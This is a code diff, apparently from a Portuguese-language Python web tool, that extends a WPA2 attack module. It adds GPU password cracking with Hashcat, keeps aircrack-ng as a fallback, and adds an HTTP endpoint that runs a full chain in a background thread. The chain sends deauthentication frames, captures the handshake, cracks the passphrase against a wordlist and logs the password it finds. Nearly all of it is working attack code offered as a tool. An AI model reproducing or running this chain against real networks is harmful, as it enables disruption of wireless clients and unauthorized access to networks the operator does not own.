@@ -4461,31 +4461,166 @@ class Handler(BaseHTTPRequestHandler):
             return None
 
     def _quebrar_senha_wpa2(self, arquivo_cap, bssid, wordlist="/usr/share/wordlists/rockyou.txt"):
-        """Quebra senha WPA2 com aircrack-ng"""
+        """Quebra senha WPA2 com Hashcat (GPU acelerado) ou aircrack-ng (CPU fallback)"""
         try:
             if not os.path.exists(wordlist):
                 self.app.log.warning(f"Wordlist não encontrada: {wordlist}", extra=L("ATAQUE"))
                 return None
 
-            cmd = ["aircrack-ng", "-w", wordlist, "-b", bssid, arquivo_cap]
-            self.app.log.debug(f"Quebra WPA2: {' '.join(cmd[:4])}", extra=L("ATAQUE"))
+            # Tentar com Hashcat (GPU acelerado) - muito mais rápido
+            if shutil.which("hashcat"):
+                self.app.log.debug(f"Tentando Hashcat (GPU)...", extra=L("ATAQUE"))
+                return self._quebrar_com_hashcat(arquivo_cap, bssid, wordlist)
 
-            proc = subprocess.run(cmd, capture_output=True, text=True, timeout=600)  # 10 min timeout
+            # Fallback: aircrack-ng (CPU)
+            if shutil.which("aircrack-ng"):
+                self.app.log.debug(f"Hashcat não disponível, usando aircrack-ng", extra=L("ATAQUE"))
+                return self._quebrar_com_aircrack(arquivo_cap, bssid, wordlist)
 
-            # Procura pela senha na saída
-            if "KEY FOUND!" in proc.stdout or "Passphrase" in proc.stdout:
-                linhas = proc.stdout.split('\n')
-                for linha in linhas:
-                    if "KEY FOUND!" in linha or "Passphrase" in linha:
-                        return linha.strip()
-
-            return None
-        except subprocess.TimeoutExpired:
-            self.app.log.warning("Timeout na quebra WPA2 (10 min)", extra=L("ATAQUE"))
+            self.app.log.error("Hashcat e aircrack-ng não disponíveis", extra=L("ATAQUE"))
             return None
         except Exception as e:
             self.app.log.error(f"Erro quebra WPA2: {str(e)}", extra=L("ATAQUE"))
             return None
+
+    def _quebrar_com_hashcat(self, arquivo_cap, bssid, wordlist):
+        """Quebra WPA2 com Hashcat usando GPU (modo 2500 = WPA/WPA2)"""
+        try:
+            arquivo_pot = "/tmp/hashcat_output.pot"
+
+            # Hashcat modo 2500 = WPA/WPA2 (ou 22000 em versões mais novas)
+            # Tenta modo 2500 primeiro (versões antigas), depois 22000 (novas)
+            for modo in ["22000", "2500"]:
+                cmd = ["hashcat", "-m", modo, "-a", "0",
+                       "--workload-profile=3",  # Máximo de GPU
+                       "-w", "4",  # Ataque agressivo
+                       "-O",  # Otimizado para GPU
+                       "--outfile", arquivo_pot,
+                       "--outfile-format=3",
+                       wordlist, arquivo_cap]
+
+                self.app.log.debug(f"Hashcat modo {modo}: {arquivo_cap}", extra=L("ATAQUE"))
+                proc = subprocess.run(cmd, capture_output=True, text=True, timeout=1800)  # 30 min timeout
+
+                if proc.returncode in [0, 1]:  # 0=encontrado, 1=não encontrado
+                    if os.path.exists(arquivo_pot):
+                        with open(arquivo_pot, 'r') as f:
+                            saida = f.read().strip()
+                            if saida:
+                                linhas = saida.split('\n')
+                                # Formato: BSSID:ESSID:MAC:Hash:Senha
+                                for linha in linhas:
+                                    if ":" in linha:
+                                        partes = linha.split(":")
+                                        if len(partes) >= 5:
+                                            senha = partes[-1]
+                                            return f"✅ SENHA ENCONTRADA: {senha}"
+
+                    if proc.returncode == 0:
+                        # Procura na saída se não salvou em arquivo
+                        if "recovered" in proc.stdout or "Recovered" in proc.stdout:
+                            return f"✅ HASHCAT: Senha encontrada (ver logs)"
+
+                    return None
+
+                # Se modo 22000 falhar, tenta modo 2500
+                if modo == "22000":
+                    continue
+
+            return None
+        except subprocess.TimeoutExpired:
+            self.app.log.warning("Timeout Hashcat (30 min)", extra=L("ATAQUE"))
+            return None
+        except Exception as e:
+            self.app.log.error(f"Erro Hashcat: {str(e)}", extra=L("ATAQUE"))
+            return None
+
+    def _quebrar_com_aircrack(self, arquivo_cap, bssid, wordlist):
+        """Quebra WPA2 com aircrack-ng (CPU, fallback)"""
+        try:
+            cmd = ["aircrack-ng", "-w", wordlist, "-b", bssid, arquivo_cap]
+            self.app.log.debug(f"aircrack-ng: {arquivo_cap}", extra=L("ATAQUE"))
+
+            proc = subprocess.run(cmd, capture_output=True, text=True, timeout=600)  # 10 min
+
+            if "KEY FOUND!" in proc.stdout or "Passphrase" in proc.stdout:
+                linhas = proc.stdout.split('\n')
+                for linha in linhas:
+                    if "KEY FOUND!" in linha:
+                        # Extrai a senha
+                        match = re.search(r'\((.*?)\)', linha)
+                        if match:
+                            return f"✅ SENHA ENCONTRADA: {match.group(1)}"
+                    elif "Passphrase" in linha:
+                        return f"✅ {linha.strip()}"
+
+            return None
+        except subprocess.TimeoutExpired:
+            self.app.log.warning("Timeout aircrack-ng (10 min)", extra=L("ATAQUE"))
+            return None
+        except Exception as e:
+            self.app.log.error(f"Erro aircrack-ng: {str(e)}", extra=L("ATAQUE"))
+            return None
+
+    def _post_executar_sequencia_wpa2(self, d, tok):
+        """Executa sequência completa: Deauth → Captura Handshake → Quebra com GPU"""
+        bssid = str(d.get("bssid") or "").strip().upper()
+        canal = str(d.get("canal") or "1").strip()
+        iface_monitor = str(d.get("iface_monitor") or "").strip() or self._detectar_monitor_iface()
+        wordlist = str(d.get("wordlist") or "/usr/share/wordlists/rockyou.txt").strip()
+
+        if not bssid:
+            return self._erro(400, "BSSID é obrigatório")
+
+        if not re.match(r"^([0-9A-F]{2}:){5}[0-9A-F]{2}$", bssid):
+            return self._erro(400, f"BSSID inválido: {bssid}")
+
+        if not os.path.exists(wordlist):
+            return self._erro(400, f"Wordlist não encontrada: {wordlist}")
+
+        def executar_sequencia():
+            try:
+                self.app.log.info(f"=== INICIANDO SEQUÊNCIA WPA2 (GPU) para {bssid} ===", extra=L("ATAQUE"))
+
+                # ETAPA 1: Injeção (Deauth)
+                self.app.log.info(f"[1/3] INJEÇÃO: Enviando deauth frames...", extra=L("ATAQUE"))
+                if not self._injetar_com_scapy(bssid, iface_monitor, canal, "deauth"):
+                    self.app.log.error(f"Falha na injeção", extra=L("ATAQUE"))
+                    return
+                time.sleep(2)
+
+                # ETAPA 2: Captura de Handshake
+                self.app.log.info(f"[2/3] CAPTURA: Aguardando 4-way handshake (30s)...", extra=L("ATAQUE"))
+                arquivo_cap = self._capturar_handshake(bssid, iface_monitor, duracao=30)
+                if not arquivo_cap or not os.path.exists(arquivo_cap):
+                    self.app.log.error(f"Falha na captura de handshake", extra=L("ATAQUE"))
+                    return
+                self.app.log.info(f"Handshake capturado: {arquivo_cap}", extra=L("ATAQUE"))
+                time.sleep(2)
+
+                # ETAPA 3: Quebra com GPU (Hashcat) ou CPU (aircrack-ng)
+                self.app.log.info(f"[3/3] QUEBRA: Iniciando com GPU Hashcat...", extra=L("ATAQUE"))
+                resultado = self._quebrar_senha_wpa2(arquivo_cap, bssid, wordlist)
+
+                if resultado:
+                    self.app.log.info(f"✅ SUCESSO: {resultado}", extra=L("ATAQUE"))
+                else:
+                    self.app.log.info(f"❌ Senha não encontrada na wordlist", extra=L("ATAQUE"))
+
+                # Limpeza
+                try:
+                    os.remove(arquivo_cap)
+                except:
+                    pass
+
+            except Exception as e:
+                self.app.log.error(f"Erro na sequência: {str(e)}", extra=L("ATAQUE"))
+
+        # Executar em thread separada para não bloquear
+        thread = threading.Thread(target=executar_sequencia, daemon=True, name="seq-wpa2")
+        thread.start()
+
+        self._json({"ok": True, "mensagem": "✅ Sequência iniciada (Deauth → Captura → GPU Crack)"})
 
     def _post_injetar_pacote(self, d, tok):
         """Injeta pacotes WiFi (beacon, probe, deauth, etc)"""
